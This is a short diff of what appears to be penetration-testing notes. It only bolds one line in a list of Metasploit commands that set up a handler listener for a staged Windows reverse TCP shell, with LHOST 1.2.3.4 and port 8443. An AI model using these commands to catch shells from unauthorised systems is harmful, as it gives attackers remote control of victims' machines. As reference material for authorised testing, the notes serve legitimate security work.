@@ -3,7 +3,7 @@
 * For STAGED reversed shell: (Ref: this https://blog.rapid7.com/2009/12/28/exploiting-microsoft-iis-with-metasploit)
 > * msfconsole
 > * msf> use exploit/multi/handler
-> * msf (handler) > set PAYLOAD windows/shell/reverse_tcp
+> * msf (handler) > **set PAYLOAD windows/shell/reverse_tcp**
 > * msf (handler) > set LHOST 1.2.3.4
 > * msf (handler) > set LPORT 8443
 > * msf (handler) > set ExitOnSession false
